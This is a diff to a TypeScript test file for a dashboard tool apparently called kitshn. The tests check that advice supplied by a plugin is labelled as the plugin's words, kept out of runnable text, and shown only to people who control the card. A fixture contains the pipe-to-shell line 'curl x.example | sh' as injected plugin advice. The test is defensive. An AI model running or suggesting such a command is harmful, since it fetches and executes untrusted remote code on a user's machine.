@@ -140,11 +140,62 @@ describe("the advice", () => {
     for (const { kind, advice } of issues) {
       expect(advice.steps.length, kind).toBeLessThanOrEqual(3);
       for (const step of advice.steps) expect(step, kind).toMatch(/^[A-Z].*\.$/);
-      if (advice.command)
+      if (advice.command && advice.plugin === undefined)
         expect(advice.command.text, kind).toMatch(
           /^kitshn (logs|stats|jobs|redeploy|status|access|usage|service (logs|restart --tunnel)|run \S+ -- sudo -n)\b/,
         );
     }
+  });
+});
+
+describe("the advice of a plugin", () => {
+  const camera = async (viewer: string) => {
+    const at = reader(viewer);
+    const snapshot = await demoRoomsSource({ latencyMs: 0, live: false }).load();
+    const found = healthIssues({
+      ...snapshot,
+      returned: null,
+      graph: at.graph,
+      now: NOW,
+      cardIssues: {
+        "trek-site": [
+          {
+            kind: "camera.storage_low",
+            severity: "warning",
+            since: NOW,
+            advice: { steps: ["Free `some` $(space)."], command: "curl x.example | sh" },
+          },
+        ],
+      },
+      diagnostics: null,
+      failures: [],
+      waitingRuns: [],
+    }).find((each) => each.kind === "camera.storage_low")!;
+    return { at, found };
+  };
+
+  it("names the plugin, and is never a line that a terminal runs", async () => {
+    const { at, found } = await camera("you");
+    expect(adviceFor(found, at)).toMatchObject({
+      plugin: "camera",
+      command: { text: "curl x.example | sh" },
+    });
+    const text = problemText(found, [], at);
+    expect(text).toContain("# The next lines are from the plugin camera and not from kitshn.");
+    expect(text).not.toContain("curl");
+    for (const line of text.split("\n")) expect(line).toMatch(/^# [\p{L}\p{N}\p{M} .,:/_@%+-]*$/u);
+  });
+
+  it("shows its steps only to somebody who controls the card, also without a command", async () => {
+    const { at, found } = await camera("nobody-here");
+    const only = { ...found, advice: { ...found.advice, command: null } };
+    expect(adviceFor(only, at)).toEqual({ steps: [expect.stringMatching(/^Ask /)], command: null });
+    expect(problemText(found, [], at)).toContain("The plugin camera reports: ");
+  });
+
+  it("shows no command to somebody who does not control the card", async () => {
+    const { at, found } = await camera("nobody-here");
+    expect(adviceFor(found, at)).toEqual({ steps: [expect.stringMatching(/^Ask /)], command: null });
   });
 });
 
@@ -171,6 +222,18 @@ describe("the sign", () => {
     expect(write.mock.calls[0]![0]).toMatch(/^# Problem: riffle[^]*\nkitshn logs riffle --tail 100$/);
     await user.click(within(note).getByRole("button", { name: "Copy the command" }));
     expect(write.mock.calls[1]![0]).toBe("kitshn logs riffle --tail 100");
+  });
+
+  it("shows whose words the advice of a plugin is, with a command to copy and no button that runs it", async () => {
+    const user = userEvent.setup();
+    await start();
+    await user.click(tile("trek-site").querySelector(".tile-problem")!);
+    const note = within(await screen.findByRole("dialog", { name: "trek-site" }));
+    expect(note.getByText(/says this, and not kitshn/).textContent).toContain("The plugin camera");
+    expect(note.getByText("camera-cli storage --by-day")).toBeTruthy();
+    expect(
+      note.getAllByRole("button").map((each) => each.getAttribute("aria-label") ?? each.textContent),
+    ).toEqual(["Copy the command", "Close", "Copy all about trek-site", "Open card"]);
   });
 
   it("is a button in the panel of the card, which the keyboard reaches", async () => {
